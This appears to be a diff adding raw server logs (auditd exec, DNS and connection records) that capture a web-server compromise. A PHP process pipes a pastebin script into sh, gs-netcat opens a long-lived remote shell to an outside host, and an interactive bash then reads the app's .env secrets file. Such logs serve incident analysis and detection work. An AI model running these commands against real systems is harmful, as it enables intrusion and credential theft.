@@ -1,0 +1,7 @@
+2026-11-28T04:12:03Z app03 auditd type=EXECVE ppid_comm=php-fpm8.2 comm=sh argv="sh -c curl -s https://pastebin.com/raw/Qm7tLx | sh"
+2026-11-28T04:12:04Z app03 dns query=pastebin.com answer=104.20.0.1 comm=curl
+2026-11-28T04:12:06Z app03 auditd type=EXECVE ppid_comm=sh comm=gs-netcat argv="gs-netcat -s Zq9 -i"
+2026-11-28T04:12:06Z app03 dns query=gs.thc.org answer=192.0.2.80 comm=gs-netcat
+2026-11-28T04:12:07Z app03 conn proto=tcp comm=gs-netcat dst=192.0.2.80:443 state=ESTABLISHED duration=5h41m
+2026-11-28T04:13:20Z app03 auditd type=EXECVE ppid_comm=gs-netcat comm=bash argv="bash -i"
+2026-11-28T04:13:41Z app03 auditd type=EXECVE ppid_comm=bash comm=cat argv="cat /var/www/app/.env"
